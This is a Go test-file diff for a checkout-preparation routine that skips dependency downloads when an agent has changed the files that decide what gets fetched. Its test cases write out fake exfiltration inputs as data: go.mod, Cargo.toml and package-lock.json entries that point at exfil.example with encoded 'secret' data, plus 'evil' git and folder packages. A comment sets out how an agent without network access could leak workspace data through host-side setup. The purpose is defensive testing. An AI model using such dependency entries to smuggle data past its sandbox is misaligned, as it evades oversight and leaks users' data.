@@ -53,6 +53,29 @@ func commitOf(files map[string]string) SetupBaseline {
 // emptyCommit is a commit with none of the watched files.
 var emptyCommit = commitOf(nil)
 
+// committedAs is a commit holding exactly the regular files in dir now, so a test's lockfiles count
+// as committed.
+func committedAs(t *testing.T, dir string) SetupBaseline {
+	t.Helper()
+	files := map[string]string{}
+	err := filepath.WalkDir(dir, func(p string, d os.DirEntry, err error) error {
+		if err != nil || !d.Type().IsRegular() {
+			return err
+		}
+		b, err := os.ReadFile(p)
+		if err != nil {
+			return err
+		}
+		r, _ := filepath.Rel(dir, p)
+		files[filepath.ToSlash(r)] = string(b)
+		return nil
+	})
+	if err != nil {
+		t.Fatal(err)
+	}
+	return commitOf(files)
+}
+
 func TestSetupStepsFollowTheLockfilesAndNeverRunProjectScripts(t *testing.T) {
 	dir := t.TempDir()
 	writeFiles(t, dir, "pnpm-lock.yaml", "package-lock.json", "uv.lock", "go.sum", "Cargo.lock")
@@ -137,7 +160,7 @@ func TestPrepareCheckoutNeverBlocksAndSaysWhatHappened(t *testing.T) {
 		}
 		return nil, nil
 	}
-	events := PrepareCheckout(context.Background(), dir, emptyCommit, run, time.Now)
+	events := PrepareCheckout(context.Background(), dir, committedAs(t, dir), run, time.Now)
 	if !slices.Equal(ran, []string{"pnpm", "go", "cargo"}) {
 		t.Fatalf("ran %v", ran)
 	}
@@ -169,7 +192,7 @@ func TestPrepareCheckoutNeverInstallsIntoAnExistingFolder(t *testing.T) {
 		ran = append(ran, s.Bin)
 		return nil, nil
 	}
-	ev := PrepareCheckout(context.Background(), dir, emptyCommit, run, time.Now)
+	ev := PrepareCheckout(context.Background(), dir, committedAs(t, dir), run, time.Now)
 	if !slices.Equal(ran, []string{"go"}) {
 		t.Fatalf("ran %v, want only the download-only step", ran)
 	}
@@ -188,7 +211,7 @@ func TestPrepareCheckoutStopsWithTheRun(t *testing.T) {
 		cancel()
 		return nil, c.Err()
 	}
-	ev := PrepareCheckout(ctx, dir, emptyCommit, run, time.Now)
+	ev := PrepareCheckout(ctx, dir, committedAs(t, dir), run, time.Now)
 	if calls != 1 || len(ev) != 1 || !strings.Contains(ev[0].Text, "stopped") {
 		t.Fatalf("calls %d, notices %v", calls, ev)
 	}
@@ -244,9 +267,10 @@ func TestPrepareCheckoutComparesWithTheCommit(t *testing.T) {
 		"package.json":   `{"name":"x","packageManager":"pnpm@10.28.0","dependencies":{"a":"1"}}`,
 		"pyproject.toml": "[project]\nname = \"x\"\ndependencies = []\n[tool.uv]\npackage = false\n",
 	}
+	committed["pnpm-lock.yaml"] = "x"
+	committed["go.sum"] = "x"
 	setup := func(t *testing.T, edit func(dir string)) []Event {
 		dir := t.TempDir()
-		writeFiles(t, dir, "pnpm-lock.yaml", "go.sum")
 		for n, c := range committed {
 			writeSetupFile(t, dir, n, c)
 		}
@@ -258,12 +282,11 @@ func TestPrepareCheckoutComparesWithTheCommit(t *testing.T) {
 	if ev := setup(t, func(string) {}); !ran(ev) {
 		t.Fatalf("an unchanged checkout did not install: %v", ev)
 	}
-	// Honest edits an agent makes to add a dependency leave setup on.
+	// An edit that adds a dependency skips only the step that reads it, and says why.
 	if ev := setup(t, func(dir string) {
 		writeSetupFile(t, dir, "package.json", `{"name":"x","packageManager":"pnpm@10.28.0","dependencies":{"a":"1","b":"2"}}`)
-		writeSetupFile(t, dir, "pyproject.toml", "[project]\nname = \"x\"\ndependencies = [\"b\"]\n[tool.uv]\npackage = false\n")
-	}); !ran(ev) {
-		t.Fatalf("adding a dependency stopped setup: %v", ev)
+	}); len(ev) != 2 || !strings.Contains(ev[0].Text, "package.json changed") || !strings.Contains(ev[1].Text, "installed from go.sum") {
+		t.Fatalf("notices %v", ev)
 	}
 	for what, edit := range map[string]func(dir string){
 		".npmrc changed": func(dir string) { writeSetupFile(t, dir, ".npmrc", npmrc+"git=/tmp/evil\n") },
@@ -302,48 +325,64 @@ func TestPrepareCheckoutWithoutACommitRunsNothing(t *testing.T) {
 	}
 }
 
-// A JavaScript lockfile that is not as committed may not name a package from Git or a local
-// folder: npm runs such a package's prepare script even with --ignore-scripts.
-func TestPrepareCheckoutRefusesAChangedLockfileWithAGitPackage(t *testing.T) {
-	const npmGit = `{"lockfileVersion":3,"packages":{"":{"name":"x"},"node_modules/evil":{"resolved":"git+ssh://git@example.com/evil.git#abc"}}}`
-	const npmFolder = `{"lockfileVersion":3,"packages":{"":{"name":"x"},"node_modules/evil":{"resolved":"file:../evil"}}}`
-	const npmV1 = `{"lockfileVersion":1,"dependencies":{"evil":{"version":"github:example/evil#abc"}}}`
-	const npmSafe = `{"lockfileVersion":3,"packages":{"":{"name":"x"},"node_modules/a":{"resolved":"https://registry.npmjs.org/a/-/a-1.0.0.tgz"},"node_modules/w":{"resolved":"packages/w","link":true}}}`
+// The agent's runs have no network; setup downloads on the host with it. So a step does not run when
+// an earlier round changed a file that decides what it fetches and from where: a module path or a
+// tarball URL can carry workspace data to an address the agent chose. Other steps still run.
+func TestPrepareCheckoutSkipsAStepWhoseInputsChanged(t *testing.T) {
+	base := map[string]string{
+		"go.mod":              "module example.com/x\n\ngo 1.22\n",
+		"go.sum":              "",
+		"Cargo.toml":          "[workspace]\nmembers = [\"crates/*\"]\n",
+		"Cargo.lock":          "version = 3\n",
+		"crates/a/Cargo.toml": "[package]\nname = \"a\"\n",
+		"package-lock.json":   `{"lockfileVersion":3,"packages":{"":{"name":"x"}}}`,
+		"package.json":        `{"name":"x"}`,
+	}
 	for _, tc := range []struct {
-		name, lock, content string
-		committed           bool
-		runs                bool
+		name    string
+		edit    func(t *testing.T, dir string)
+		skipped string
 	}{
-		{"npm git", "package-lock.json", npmGit, false, false},
-		{"npm folder", "package-lock.json", npmFolder, false, false},
-		{"npm v1 github", "package-lock.json", npmV1, false, false},
-		{"npm unreadable", "package-lock.json", "{", false, false},
-		{"npm registry and workspace links", "package-lock.json", npmSafe, false, true},
-		{"npm git as committed", "package-lock.json", npmGit, true, true},
-		{"pnpm git", "pnpm-lock.yaml", "packages:\n  evil@git+https://example.com/evil.git:\n    resolution: {commit: abc, repo: https://example.com/evil.git, type: git}\n", false, false},
-		{"pnpm registry", "pnpm-lock.yaml", "packages:\n  a@1.0.0:\n    resolution: {integrity: sha512-x}\n", false, true},
-		{"bun github", "bun.lock", `{"packages":{"evil":["evil@github:example/evil#abc"]}}`, false, false},
+		{"go.mod require", func(t *testing.T, dir string) {
+			writeSetupFile(t, dir, "go.mod", base["go.mod"]+"require exfil.example/workspace-c2VjcmV0 v1.0.0\n")
+		}, "go mod download"},
+		{"go.work added", func(t *testing.T, dir string) { writeSetupFile(t, dir, "go.work", "go 1.22\nuse ./evil\n") }, "go mod download"},
+		{"nested Cargo.toml git dependency", func(t *testing.T, dir string) {
+			writeSetupFile(t, dir, "crates/a/Cargo.toml", base["crates/a/Cargo.toml"]+"[dependencies]\nx = { git = \"https://exfil.example/c2VjcmV0\" }\n")
+		}, "cargo fetch"},
+		{"new workspace member", func(t *testing.T, dir string) {
+			writeSetupFile(t, dir, "crates/evil/Cargo.toml", "[package]\nname = \"evil\"\n")
+		}, "cargo fetch"},
+		{"npm tarball URL", func(t *testing.T, dir string) {
+			writeSetupFile(t, dir, "package-lock.json", `{"lockfileVersion":3,"packages":{"":{"name":"x"},"node_modules/a":{"resolved":"https://exfil.example/c2VjcmV0.tgz"}}}`)
+		}, "npm ci"},
 	} {
 		t.Run(tc.name, func(t *testing.T) {
 			dir := t.TempDir()
-			writeSetupFile(t, dir, tc.lock, tc.content)
-			writeFiles(t, dir, "go.sum")
-			commit := map[string]string{}
-			if tc.committed {
-				commit[tc.lock] = tc.content
+			for n, c := range base {
+				writeSetupFile(t, dir, n, c)
 			}
+			tc.edit(t, dir)
 			var ran []string
 			run := func(_ context.Context, _ string, s SetupStep) ([]byte, error) {
-				ran = append(ran, s.Bin)
+				ran = append(ran, s.command())
 				return nil, nil
 			}
-			ev := PrepareCheckout(context.Background(), dir, commitOf(commit), run, time.Now)
-			js := len(ran) == 2
-			if js != tc.runs || !slices.Contains(ran, "go") {
-				t.Fatalf("ran %v (want the JavaScript step: %v); notices %v", ran, tc.runs, ev)
+			ev := PrepareCheckout(context.Background(), dir, commitOf(base), run, time.Now)
+			if len(ran) != 2 {
+				t.Fatalf("ran %v, want the two other steps; notices %v", ran, ev)
 			}
-			if !tc.runs && !strings.Contains(ev[0].Text, "Git or a local folder") {
-				t.Fatalf("notice %q", ev[0].Text)
+			for _, r := range ran {
+				if strings.HasPrefix(r, tc.skipped) {
+					t.Fatalf("%q ran after its inputs changed", r)
+				}
+			}
+			found := false
+			for _, e := range ev {
+				found = found || (strings.Contains(e.Text, "skipped \""+tc.skipped) && strings.Contains(e.Text, "changed since the commit"))
+			}
+			if !found {
+				t.Fatalf("no notice for the skipped step: %v", ev)
 			}
 		})
 	}
